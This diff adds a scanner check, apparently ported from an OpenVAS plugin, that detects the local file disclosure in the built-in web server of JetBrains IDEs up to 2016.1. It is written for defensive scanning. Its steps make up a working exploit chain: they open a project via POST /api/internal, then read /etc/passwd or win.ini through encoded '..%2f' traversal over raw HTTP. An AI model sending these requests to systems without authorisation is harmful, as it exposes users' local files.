@@ -1,0 +1,281 @@
+# JetBrains IntelliJ-based IDEs <= 2016.1 — built-in web server: local file disclosure through an opened project
+#
+# The IDEs ship a built-in web server (port 63342 by default) whose /api/about endpoint reveals the product, its version
+# and its home folder, and whose /api/internal endpoint opens a project on request from any web page (CSRF and
+# over-permissive CORS). Once a project is open, the project web root serves files above itself through "..%2f"
+# segments, so a remote page can read local files. PyCharm ships a project of its own (helpers), which makes the
+# exploit work on a default installation.
+#
+# Detection (QoD 75 proof / 70 version only):
+#   1. GET /api/about must come from a JetBrains IDE (Server header naming PyCharm, WebStorm, CLion, DataGrip,
+#      IntelliJ IDEA, MPS, Rider or RubyMine) and carry its name, version and home folder.
+#   2. PyCharm only, intrusive: POST /api/internal with jetbrains://whatever/open//<home>/helpers opens the bundled
+#      helpers project, then GET /helpers/<..%2f x depth>/etc/passwd (or boot.ini / win.ini) must return the system
+#      file. Without a home folder, 15 well-known project names are probed for .idea/workspace.xml first and the file
+#      is read through the project found (depth 1 to 4). Sent as raw HTTP/1.0 because an HTTP client would normalise
+#      the encoded dots.
+#   3. Otherwise a release 2016.1 or older is reported on its version alone (QoD 70).
+#
+# Ported from OpenVAS/Greenbone NVT 2017/gb_jetbrains_loc_file_disc_vuln.nasl (OID 1.3.6.1.4.1.25623.1.0.107231,
+# GPL-2.0-only) with its detection plugin gb_jetbrains_ide_detection.nasl folded in. Differences: the product, version
+# and home folder are read by this feed itself; the version rule is the NVT's (2016.1 and older, patch levels above
+# 2016.1.0 are not reported); a home folder written with backslashes (Windows) is not used for the helpers branch.
+uid: 2e8d6a4c-91b7-4f03-a5d2-6c3b7e0f9a18
+name: "JetBrains IntelliJ-based IDEs built-in web server local file disclosure"
+description: |
+  Detects JetBrains IntelliJ-based IDEs (PyCharm, WebStorm, CLion, DataGrip, IntelliJ IDEA, MPS, Rider, RubyMine) of
+  release 2016.1 or older, whose built-in web server lets a remote web page open a project and read local files.
+
+  The test reads /api/about on the built-in web server (port 63342 by default), which must come from one of these IDEs
+  and names its release. For PyCharm it then opens the bundled helpers project through /api/internal (or finds one
+  of 15 well-known project names) and requests /etc/passwd, boot.ini or win.ini through encoded ..%2f segments; a
+  reply carrying the system file proves the file disclosure. Every other 2016.1 or older release is reported on its
+  version alone. The proof makes the IDE open a project, so the test is intrusive; nothing is written on the target.
+category: file-read
+cves: []
+cvss: 5.0
+severity: medium
+confidence_base: 0.30
+tags: [jetbrains, intellij, pycharm, ide, file-read, intrusive]
+services: [http, https]
+ports: [63342]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    store_as: sc
+    code: |
+      #{ rnd: rand_int(100000000, 999999999).to_string() }
+
+  - id: about
+    action: http_request
+    method: GET
+    path: "/api/about?more-true?a={{sc.rnd}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "application/xml"
+    store_as: resp
+
+  - id: parse
+    action: script
+    store_as: ide
+    code: |
+      let hd = if resp.status == 200 && "server" in resp.headers { resp.headers["server"] } else { "" };
+      let b = if resp.status == 200 && type_of(resp.body) == "string" { resp.body } else { "" };
+      let hdr = ereg("(?i)(PyCharm|WebStorm|CLion|DataGrip|IntelliJ IDEA|JetBrains MPS|JetBrains Rider|RubyMine)", hd);
+      let nm = eregmatch("\"name\"\\s*:\\s*\"((PyCharm|WebStorm|CLion|DataGrip|IntelliJ|JetBrains|RubyMine)[^\"]*)\"", b);
+      let name = if nm.len() > 1 { nm[1] } else { "" };
+      let vm = if name != "" { eregmatch("([0-9]{4}\\.[0-9]+(\\.[0-9]+)*)", name) } else { [] };
+      let ver = if vm.len() > 1 { vm[1] } else { "" };
+      let y = 0; let mi = 0; let r = 0;
+      if ver != "" {
+        let p = ver.split(".");
+        y = p[0].parse_int();
+        if p.len() > 1 { mi = p[1].parse_int(); }
+        if p.len() > 2 { r = p[2].parse_int(); }
+      }
+      let hm = eregmatch("\"homePath\"\\s*:\\s*\"(/[^\"]*)\"", b);
+      let home = if hm.len() > 1 { hm[1] } else { "" };
+      let n = 0;
+      let dots = "";
+      if home != "" {
+        for c in (home + "/helpers").chars() { if c == '/' { n += 1; dots += "..%2f"; } }
+      }
+      let ok = hdr && name != "" && ver != "";
+      #{ ok: ok, name: name, ver: ver, home: home, dots: dots,
+         py: ok && ereg("^PyCharm", name),
+         old: ok && (y < 2016 || (y == 2016 && (mi < 1 || (mi == 1 && r == 0)))) }
+
+  - id: init-proof
+    action: set_var
+    var_name: proof
+    var_value: {ok: false, url: ""}
+
+  - id: init-leak
+    action: set_var
+    var_name: leak
+    var_value: {connected: false, banner: ""}
+
+  - id: init-proj
+    action: set_var
+    var_name: proj
+    var_value: {name: ""}
+
+  # --- PyCharm, home folder known: open the bundled helpers project
+  - id: open-helpers
+    action: http_request
+    method: POST
+    path: "/api/internal"
+    port: "{{port}}"
+    condition: 'ide.py && ide.home != ""'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: '{"url": "jetbrains://whatever/open//{{ide.home}}/helpers"}'
+    store_as: opened
+
+  - id: init-leak-h
+    action: set_var
+    var_name: leak
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: item
+      over:
+        - {pat: "root:.*:0:[01]:", file: etc/passwd}
+        - {pat: "\\[boot loader\\]", file: boot.ini}
+        - {pat: "; for 16-bit app support", file: winnt/win.ini}
+        - {pat: "; for 16-bit app support", file: windows/win.ini}
+
+  - id: leak-helpers
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'ide.py && ide.home != "" && !proof.ok'
+    send: "GET /helpers/{{ide.dots}}{{item.file}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: leak
+
+  - id: check-helpers
+    action: script
+    store_as: proof
+    code: |
+      let b = if type_of(leak.banner) == "string" { leak.banner } else { "" };
+      if !proof.ok && ide.py && ide.home != "" && ereg("^HTTP/1\\.[01] 200", b) && ereg(item.pat, b) {
+        #{ ok: true, url: "/helpers/" + ide.dots + item.file }
+      } else { proof }
+
+  - id: report-helpers
+    action: match
+    source: proof.ok
+    pattern: "^true$"
+    condition: "proof.ok"
+    on_match:
+      finding:
+        title: "JetBrains IDE built-in web server local file disclosure"
+        description: "The built-in web server of {{ide.name}} on port {{port}} opened the bundled helpers project on request and then served a system file from outside the project (GET {{proof.url}}). A web page opened in the user's browser can read local files through it."
+        remediation: "Update the IDE to the release that fixes the built-in web server (see the vendor's security update for IntelliJ-based IDEs), or disable the built-in web server and do not run the IDE while browsing untrusted sites."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{ide.name}}: GET {{proof.url}} returned a system file from outside the project"
+      stop: true
+
+  # --- PyCharm, no home folder: look for a well-known project, then read through it
+  - id: init-guess
+    action: set_var
+    var_name: probe
+    var_value: {status: 0, body: ""}
+    loop:
+      var: item
+      over:
+        - ideas
+        - purescript
+        - image-analogies
+        - powerline-shell
+        - python-oauth2
+        - create
+        - jquery-boilerplate
+        - sqlbrite
+        - foresight.js
+        - iOS-Core-Animation-Advanced-Techniques
+        - elemental
+        - peek
+        - TheAmazingAudioEngine
+        - orientdb
+        - testing
+
+  - id: guess
+    action: http_request
+    method: GET
+    path: "/{{item}}/.idea/workspace.xml"
+    port: "{{port}}"
+    condition: 'ide.py && ide.home == "" && proj.name == ""'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "application/xml"
+    store_as: probe
+
+  - id: pick
+    action: script
+    store_as: proj
+    code: |
+      if proj.name == "" && ide.py && ide.home == "" && probe.status == 200 { #{ name: item } } else { proj }
+
+  - id: init-leak-g
+    action: set_var
+    var_name: leak
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: item
+      over:
+        - {d: "..%2f", pat: "root:.*:0:[01]:", file: etc/passwd}
+        - {d: "..%2f", pat: "\\[boot loader\\]", file: boot.ini}
+        - {d: "..%2f", pat: "; for 16-bit app support", file: winnt/win.ini}
+        - {d: "..%2f", pat: "; for 16-bit app support", file: windows/win.ini}
+        - {d: "..%2f..%2f", pat: "root:.*:0:[01]:", file: etc/passwd}
+        - {d: "..%2f..%2f", pat: "\\[boot loader\\]", file: boot.ini}
+        - {d: "..%2f..%2f", pat: "; for 16-bit app support", file: winnt/win.ini}
+        - {d: "..%2f..%2f", pat: "; for 16-bit app support", file: windows/win.ini}
+        - {d: "..%2f..%2f..%2f", pat: "root:.*:0:[01]:", file: etc/passwd}
+        - {d: "..%2f..%2f..%2f", pat: "\\[boot loader\\]", file: boot.ini}
+        - {d: "..%2f..%2f..%2f", pat: "; for 16-bit app support", file: winnt/win.ini}
+        - {d: "..%2f..%2f..%2f", pat: "; for 16-bit app support", file: windows/win.ini}
+        - {d: "..%2f..%2f..%2f..%2f", pat: "root:.*:0:[01]:", file: etc/passwd}
+        - {d: "..%2f..%2f..%2f..%2f", pat: "\\[boot loader\\]", file: boot.ini}
+        - {d: "..%2f..%2f..%2f..%2f", pat: "; for 16-bit app support", file: winnt/win.ini}
+        - {d: "..%2f..%2f..%2f..%2f", pat: "; for 16-bit app support", file: windows/win.ini}
+
+  - id: leak-project
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'ide.py && ide.home == "" && proj.name != "" && !proof.ok'
+    send: "GET /{{proj.name}}/{{item.d}}{{item.file}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: leak
+
+  - id: check-project
+    action: script
+    store_as: proof
+    code: |
+      let b = if type_of(leak.banner) == "string" { leak.banner } else { "" };
+      if !proof.ok && ide.py && ide.home == "" && proj.name != "" && ereg("^HTTP/1\\.[01] 200", b) && ereg(item.pat, b) {
+        #{ ok: true, url: "/" + proj.name + "/" + item.d + item.file }
+      } else { proof }
+
+  - id: report-project
+    action: match
+    source: proof.ok
+    pattern: "^true$"
+    condition: "proof.ok"
+    on_match:
+      finding:
+        title: "JetBrains IDE built-in web server local file disclosure"
+        description: "The built-in web server of {{ide.name}} on port {{port}} serves the open project {{proj.name}} and returned a system file from outside it (GET {{proof.url}}). A web page opened in the user's browser can read local files through it."
+        remediation: "Update the IDE to the release that fixes the built-in web server (see the vendor's security update for IntelliJ-based IDEs), or disable the built-in web server and do not run the IDE while browsing untrusted sites."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{ide.name}}: GET {{proof.url}} returned a system file from outside the project"
+      stop: true
+
+  # --- version only
+  - id: version
+    action: match
+    source: ide.old
+    pattern: "^true$"
+    condition: "ide.old"
+    on_match:
+      finding:
+        title: "JetBrains IntelliJ-based IDE 2016.1 or older with the vulnerable built-in web server"
+        description: "The built-in web server on port {{port}} belongs to {{ide.name}} (release {{ide.ver}}), a release up to 2016.1 whose web server accepts requests from any web page and can be made to open projects and serve local files."
+        remediation: "Update the IDE to the release that fixes the built-in web server (see the vendor's security update for IntelliJ-based IDEs), or disable the built-in web server."
+        confidence_delta: 0.40
+        qod: 70
+        evidence: "/api/about on port {{port}} announces {{ide.name}}"
+      stop: true
